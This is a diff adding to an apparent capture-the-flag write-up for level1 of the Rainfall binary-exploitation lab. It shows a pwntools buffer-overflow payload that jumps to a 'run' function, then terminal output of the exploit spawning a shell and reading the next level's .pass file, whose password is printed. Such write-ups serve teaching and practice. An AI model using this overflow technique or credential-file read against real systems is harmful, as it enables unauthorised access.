@@ -84,3 +84,30 @@ p.sendline(b"A"*76 + p32(elf.sym.run))
 So we wrote our payload using pwntools framework in python. The payload consists of 76 chars and the address of ``run`` function.
 
 After sending the payload, we spawned a shell as user level2 which allows us to read the ``.pass`` file in the user level2 home directory.
+
+```shell
+┌──(yuerino㉿yuerino-laptop)-[~/rainfall/level1]
+└─$ python3 script.py SSH
+[*] '/home/yuerino/rainfall/level1/level1'
+    Arch:     i386-32-little
+    RELRO:    No RELRO
+    Stack:    No canary found
+    NX:       NX disabled
+    PIE:      No PIE (0x8048000)
+    RWX:      Has RWX segments
+[+] Connecting to 192.168.184.128 on port 4242: Done
+[*] level1@192.168.184.128:
+    Distro    Ubuntu 12.04
+    OS:       linux
+    Arch:     i386
+    Version:  3.2.0
+    ASLR:     Disabled
+    Note:     Susceptible to ASLR ulimit trick (CVE-2016-3672)
+[+] Starting remote process bytearray(b'./level1') on 192.168.184.128: pid 4760
+[*] Switching to interactive mode
+Good... Wait what?
+$ $ whoami
+level2
+$ $ cat /home/user/level2/.pass
+53a4a712787f40ec66c3c26c1f4b164dcad5552b038bb0addd69bf5bf6fa8e77
+```
